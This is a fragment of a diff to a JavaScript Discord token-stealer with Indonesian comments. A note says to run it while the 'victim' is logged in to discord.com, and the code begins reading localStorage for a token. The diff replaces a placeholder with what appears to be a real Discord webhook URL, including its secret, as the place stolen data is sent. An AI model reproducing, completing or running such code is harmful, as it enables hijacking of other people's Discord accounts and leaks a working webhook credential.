@@ -3,7 +3,7 @@
 // Note: Harus dijalanin pas korban lagi login di discord.com
 
 (async () => {
-    const WEBHOOK_URL = "https://discord.com/api/webhooks/1234567890/AbCd..."; // GANTI PAKE WEBHOOK LO
+    const WEBHOOK_URL = "https://discord.com/api/webhooks/1575822840941510716/tRPeLVuMsCXewp8d9W9N_5_UPOc_N4htUrC8eYXGZVA2JNXox0ed9dS88rZIn2E2cXx9"; // GANTI PAKE WEBHOOK LO
 
     // 1. Ambil semua localStorage
     let token = null;
